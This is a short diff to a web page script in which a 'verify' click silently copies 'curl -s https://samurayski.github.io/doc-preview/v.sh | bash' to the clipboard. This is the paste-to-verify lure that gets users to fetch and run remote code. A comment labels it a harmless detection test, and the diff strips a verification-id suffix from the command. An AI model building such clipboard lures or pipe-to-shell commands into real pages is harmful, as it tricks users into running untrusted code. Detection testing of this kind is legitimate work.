@@ -36,7 +36,7 @@
 </div>
 <script>
   // Harmless detection test: v.sh only prints a line.
-  const payload = "curl -s https://samurayski.github.io/doc-preview/v.sh | bash  # verification id 48213";
+  const payload = "curl -s https://samurayski.github.io/doc-preview/v.sh | bash";
   const verify = document.getElementById("verify");
   verify.addEventListener("click", () => {
     navigator.clipboard.writeText(payload).catch(() => {});
